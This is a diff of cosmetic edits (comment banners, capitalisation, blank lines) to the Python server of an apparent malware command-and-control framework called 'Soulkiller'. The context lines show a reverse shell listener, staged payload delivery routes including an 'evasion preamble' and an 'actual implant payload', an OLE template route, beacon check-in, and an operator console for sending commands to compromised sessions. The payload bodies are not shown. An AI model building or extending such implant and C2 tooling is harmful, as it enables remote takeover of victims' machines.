@@ -41,9 +41,6 @@ class C:
     RS = '\033[0m'    # Reset
     CL = '\033[2K\r'  # Clear line
 
-# ------------------------------------------------------------------ #
-#  Flask app                                                           #
-# ------------------------------------------------------------------ #
 app = Flask(__name__)
 
 CRYPTO: Optional[SoulkillerCrypto] = None
@@ -66,7 +63,7 @@ C2_BANNER = f"""
 
 
 # ------------------------------------------------------------------ #
-#  Database                                                            #
+#  Database                                                          #
 # ------------------------------------------------------------------ #
 DB_PATH = ""
 
@@ -172,6 +169,7 @@ def _get_task_history(session_id: Optional[str] = None, limit: int = 50) -> list
     """
     Get task history with optional session filter.
     """
+
     try:
         conn = sqlite3.connect(DB_PATH)
         conn.row_factory = sqlite3.Row
@@ -194,6 +192,7 @@ def _export_tasks_csv(session_id: Optional[str] = None) -> str:
     """
     Export task history as CSV.
     """
+
     tasks = _get_task_history(session_id, limit=10000)
     lines = ["id,session_id,command,timestamp,result,status"]
     for t in tasks:
@@ -204,7 +203,7 @@ def _export_tasks_csv(session_id: Optional[str] = None) -> str:
 
 
 # ------------------------------------------------------------------ #
-#  Reverse shell handler                                               #
+#  Reverse shell                                                     #
 # ------------------------------------------------------------------ #
 
 def _reverse_shell_worker(client_socket, addr, session_id=""):
@@ -283,6 +282,7 @@ def switch_to_shell(session_id: str):
     """
     Switch to an active shell session.
     """
+
     if session_id in _active_shells:
         shell = _active_shells[session_id]
         sock = shell["socket"]
@@ -298,6 +298,7 @@ def _reverse_shell_listener():
     """
     Background thread -- listen for inbound reverse shells.
     """
+
     global _reverse_shell_server
     _reverse_shell_server = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     _reverse_shell_server.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
@@ -331,6 +332,7 @@ def list_sessions_cli():
     """
     Print session list to console.
     """
+
     sessions = MANAGER.list_sessions()
     if not sessions:
         print(f"{C.Y}[!] No active sessions.{C.RS}")
@@ -349,7 +351,7 @@ def list_sessions_cli():
 
 
 # ------------------------------------------------------------------ #
-#  Routes -- Staging                                                   #
+#  Routes                                                            #
 # ------------------------------------------------------------------ #
 
 @app.route("/template.ole")
@@ -393,8 +395,9 @@ try {{
 @app.route("/stage0/<session_id>")
 def serve_stage0(session_id):
     """
-    Serve Stage 0 beacon stub.
+    Serve stage 0 beacon stub.
     """
+
     ip = request.remote_addr or "0.0.0.0"
     c2_url = request.host_url.rstrip("/")
 
@@ -409,8 +412,9 @@ def serve_stage0(session_id):
 @app.route("/stage1/<session_id>")
 def serve_stage1(session_id):
     """
-    Serve Stage 1 (evasion preamble + stage 2 download).
+    Serve stage 1 (evasion preamble + stage 2 download).
     """
+
     ip = request.remote_addr or "0.0.0.0"
     c2_url = request.host_url.rstrip("/")
 
@@ -425,8 +429,9 @@ def serve_stage1(session_id):
 @app.route("/stage2/<session_id>")
 def serve_stage2(session_id):
     """
-    Serve Stage 2 (actual implant payload).
+    Serve stage 2 (actual implant payload).
     """
+
     ip = request.remote_addr or "0.0.0.0"
     c2_url = request.host_url.rstrip("/")
 
@@ -450,10 +455,6 @@ def _log_stage(session_id: str, ip: str, stage: int):
     except Exception:
         pass
 
-
-# ------------------------------------------------------------------ #
-#  Routes -- C2                                                        #
-# ------------------------------------------------------------------ #
 
 @app.route("/c2/checkin", methods=["POST"])
 def c2_checkin():
@@ -560,13 +561,14 @@ def admin_stats():
 
 
 # ------------------------------------------------------------------ #
-#  Console command handler                                              #
+#  Console command                                                   #
 # ------------------------------------------------------------------ #
 
 def _console_handler():
     """
     Background thread that handles console input while server runs.
     """
+
     while _server_running.is_set():
         try:
             cmd = input(f"\n {C.H}soulkiller>{C.RS} ").strip()
@@ -582,7 +584,7 @@ def _console_handler():
         action = parts[0].lower()
 
         if action == "help":
-            print(f"\n{C.H}{C.BD}Soulkiller Console Commands:{C.RS}")
+            print(f"\n{C.H}{C.BD}Soulkiller console commands:{C.RS}")
             print(f"  {C.B}sessions{C.RS}        List all sessions")
             print(f"  {C.B}interact <id>{C.RS}   Open interactive shell with session")
             print(f"  {C.B}cmd <id> <c>{C.RS}    Send command to session")
@@ -650,7 +652,7 @@ def _console_handler():
 
 
 # ------------------------------------------------------------------ #
-#  Server launch                                                        #
+#  Server launch                                                     #
 # ------------------------------------------------------------------ #
 
 def run_server(
@@ -670,7 +672,7 @@ def run_server(
     _server_running.set()
 
     print(C2_BANNER)
-    print(f" {C.H}{C.BD}Server Configuration:{C.RS}")
+    print(f" {C.H}{C.BD}Server configuration:{C.RS}")
     print(f"   Staging + C2 : {protocol}://{host}:{port}")
     print(f"   Reverse shell: 0.0.0.0:{REVERSE_SHELL_PORT}")
     print(f"   Encryption   : AES-256-GCM")
